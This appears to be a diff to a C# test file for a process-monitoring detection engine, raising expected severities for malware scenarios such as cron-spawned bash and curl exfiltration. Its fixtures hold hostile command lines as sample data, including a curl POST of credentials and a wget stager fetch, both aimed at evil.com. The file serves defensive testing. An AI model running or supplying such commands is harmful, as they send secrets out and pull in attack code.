@@ -974,7 +974,7 @@ var m0 = DateTime.UtcNow;
     var m2Event = new ProcessEvent(2002, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash -c 'malware'", m0);
     var m2Alerts = engine.Process(m2Event, m0);
     Check("malware M2: bash spawned by cron fires cron-child", m2Alerts.Any(a => a.RuleName == "cron-child"));
-    Check("malware M2: cron-child has Alert severity", m2Alerts.Any(a => a.RuleName == "cron-child" && a.Severity == Severity.Alert));
+    Check("malware M2: cron-child has Quarantine severity", m2Alerts.Any(a => a.RuleName == "cron-child" && a.Severity == Severity.Quarantine));
 }
 
 // M3: beaconing to C2 port — three connections within window should fire beacon
@@ -1000,7 +1000,7 @@ var m0 = DateTime.UtcNow;
     var curlEvent = new ProcessEvent(2004, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -X POST http://evil.com/creds", m0);
     var curlAlerts = engine.Process(curlEvent, m0);
     Check("malware M4: curl to suspicious endpoint fires fetcher-exfil", curlAlerts.Any(a => a.RuleName == "fetcher-exfil"));
-    Check("malware M4: fetcher-exfil has Alert severity", curlAlerts.Any(a => a.RuleName == "fetcher-exfil" && a.Severity == Severity.Alert));
+    Check("malware M4: fetcher-exfil has Kill severity", curlAlerts.Any(a => a.RuleName == "fetcher-exfil" && a.Severity == Severity.Kill));
 
     var wgetEvent = new ProcessEvent(2005, 1, "init", "wget", "/usr/bin/wget", "/tmp", 1000, "wget -d http://evil.com/stager", m0.AddSeconds(1));
     var wgetAlerts = engine.Process(wgetEvent, m0.AddSeconds(1));
@@ -1029,7 +1029,7 @@ var m0 = DateTime.UtcNow;
     var privEscEvent = new ProcessEvent(2007, 1, "init", "python3", "/tmp/exploit.py", "/tmp", 1000, "python3 exploit.py", m0);
     var privEscAlerts = engine.Process(privEscEvent, m0);
     Check("malware M6: non-root process fires non-root-only rule", privEscAlerts.Any(a => a.RuleName == "non-root-only"));
-    Check("malware M6: non-root-only has Alert severity", privEscAlerts.Any(a => a.RuleName == "non-root-only" && a.Severity == Severity.Alert));
+    Check("malware M6: non-root-only has Kill severity", privEscAlerts.Any(a => a.RuleName == "non-root-only" && a.Severity == Severity.Kill));
 }
 
 // M7: malicious script in /tmp with network activity
